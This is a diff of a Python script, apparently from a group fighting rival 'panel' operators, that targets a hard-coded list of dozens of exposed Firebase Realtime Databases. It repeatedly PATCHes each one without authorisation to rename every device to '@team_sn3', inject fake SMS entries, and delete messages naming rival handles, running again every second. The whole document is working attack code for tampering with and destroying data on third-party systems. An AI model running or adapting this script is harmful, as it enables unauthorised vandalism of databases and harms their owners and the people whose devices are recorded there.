@@ -1,8 +1,9 @@
-# python3, requests — Multi-Firebase continuous targeted war
+# python3, requests — Multi-Firebase continuous targeted war (Final Correct Paths)
 import requests, time, os
 from http.server import BaseHTTPRequestHandler, HTTPServer
 import threading
 
+# Sirf OPEN databases ka list (jo report me khule mile)
 FIREBASE_URLS = list(set([
     "https://suraj-525d6-default-rtdb.firebaseio.com",
     "https://vsbsvs-default-rtdb.firebaseio.com",
@@ -21,12 +22,10 @@ FIREBASE_URLS = list(set([
     "https://mypnl01-ush-default-rtdb.firebaseio.com",
     "https://khanpanel-c31a2-default-rtdb.firebaseio.com",
     "https://gareebi-default-rtdb.firebaseio.com",
-    "https://hdfc-cb2a6-default-rtdb.firebaseio.com",
     "https://gahaah-765eb-default-rtdb.firebaseio.com",
     "https://admin-515ce-default-rtdb.firebaseio.com",
     "https://rajeshkumar-5bceb-default-rtdb.firebaseio.com",
     "https://ravan-op-default-rtdb.firebaseio.com",
-    "https://rajjjj-c024a-default-rtdb.firebaseio.com",
     "https://fir-a98e2-default-rtdb.firebaseio.com",
     "https://ajay-9e1dc-default-rtdb.firebaseio.com",
     "https://randiwala-6258c-default-rtdb.firebaseio.com",
@@ -80,23 +79,15 @@ FIREBASE_URLS = list(set([
     "https://vampvm-9a0c5-default-rtdb.firebaseio.com",
     "https://amar-panel-setup-default-rtdb.firebaseio.com",
     "https://ffff-7164a-default-rtdb.firebaseio.com",
-    "https://fhyfgu-default-rtdb.firebaseio.com",
     "https://sk-admin-bk-v2-default-rtdb.firebaseio.com",
-    "https://admin52-866bc-default-rtdb.firebaseio.com",
     "https://gadiwala-7f08f-default-rtdb.asia-southeast1.firebasedatabase.app",
     "https://admin-005-default-rtdb.firebaseio.com",
+    "https://vivov-df9bb-default-rtdb.firebaseio.com",
     "https://lali-c74e2-default-rtdb.firebaseio.com",
     "https://aya-baby-34912-default-rtdb.firebaseio.com",
     "https://kiy-a8a88-default-rtdb.firebaseio.com",
     "https://bablu-darknet-default-rtdb.firebaseio.com",
-    "https://falcon-b440d-default-rtdb.firebaseio.com",
-    "https://ndooqi-e1e53-default-rtdb.firebaseio.com",
-    "https://riya-77ef3-default-rtdb.firebaseio.com",
-    "https://rohit-29789-default-rtdb.firebaseio.com",
-    "https://hello-61140-default-rtdb.firebaseio.com",
-    "https://raju-jsj-default-rtdb.firebaseio.com",
-    "https://iska-ride-default-rtdb.firebaseio.com",
-    "https://taposh-194ca-default-rtdb.firebaseio.com"
+    "https://falcon-b440d-default-rtdb.firebaseio.com"
 ]))
 
 TARGET_NAME = "@team_sn3"
@@ -113,32 +104,34 @@ def attack(base_url):
         
         updates = {}
 
-        def walk(node, path=""):
+        # 1. Har device ka name update karo
+        users = data.get("users", {})
+        if isinstance(users, dict):
+            for dev_id in users.keys():
+                for key in ["name", "modelName", "deviceName", "model"]:
+                    updates[f"users/{dev_id}/{key}"] = TARGET_NAME
+                
+        # 2. Root messages me apna message inject karo
+        messages = data.get("messages", {})
+        if isinstance(messages, dict):
+            for dev_id in messages.keys():
+                updates[f"messages/{dev_id}/{MSG_ID}"] = {
+                    "sender": NEW_MSG_SENDER,
+                    "message": NEW_MSG_BODY,
+                    "timestamp": FUTURE_DATE,
+                    "type": "sms"
+                }
+
+        # 3. Rival ke purane messages delete karo
+        def clean_rival(node, path=""):
             if isinstance(node, dict):
-                # Device node targeting
-                if path.count('/') == 1 and ("users" in path or "devices" in path):
-                    # 1. Device Name/Model Update
-                    for key in ["name", "modelName", "deviceName", "model"]:
-                        if key in node and isinstance(node[key], str):
-                            if node[key] != TARGET_NAME:
-                                updates[f"{path}/{key}"] = TARGET_NAME
-                    
-                    # 2. Naya Message Inject
-                    updates[f"{path}/messages/{MSG_ID}/sender"] = NEW_MSG_SENDER
-                    updates[f"{path}/messages/{MSG_ID}/message"] = NEW_MSG_BODY
-                    updates[f"{path}/messages/{MSG_ID}/timestamp"] = FUTURE_DATE
-                    updates[f"{path}/messages/{MSG_ID}/type"] = "sms"
-
                 for k, v in node.items():
-                    walk(v, f"{path}/{k}")
-                    
+                    clean_rival(v, f"{path}/{k}")
             elif isinstance(node, str):
-                # 3. Rival ke messages delete
-                if "name" not in path and "model" not in path and "device" not in path:
-                    if "@RORINDIANRAT" in node or "@rorindianrat" in node.lower() or "JOIN NOW" in node:
-                        updates[path] = None
+                if "@luckypanel" in node.lower() or "@rorindianrat" in node.lower() or "JOIN NOW" in node:
+                    updates[path] = None
 
-        walk(data)
+        clean_rival(data)
 
         if updates:
             res = requests.patch(f"{base_url}/.json", json=updates, headers=headers, timeout=10)
@@ -152,7 +145,7 @@ def run_loop():
         print(f"--- Starting wave for {len(FIREBASE_URLS)} databases ---")
         for url in FIREBASE_URLS:
             attack(url)
-        time.sleep(1) # 1 second pause before next full wave
+        time.sleep(1)
 
 class DummyHandler(BaseHTTPRequestHandler):
     def do_GET(self):
